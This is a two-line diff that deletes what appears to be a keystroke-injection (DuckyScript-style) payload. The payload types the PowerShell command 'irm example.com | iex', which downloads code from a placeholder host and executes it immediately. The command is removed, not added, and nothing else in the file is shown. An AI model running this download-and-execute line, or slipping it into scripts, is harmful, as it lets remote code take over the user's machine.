@@ -1,2 +1,0 @@
-DEFINE POWERSHEL_CODE example.com
-STRING irm POWERSHEL_CODE | iex
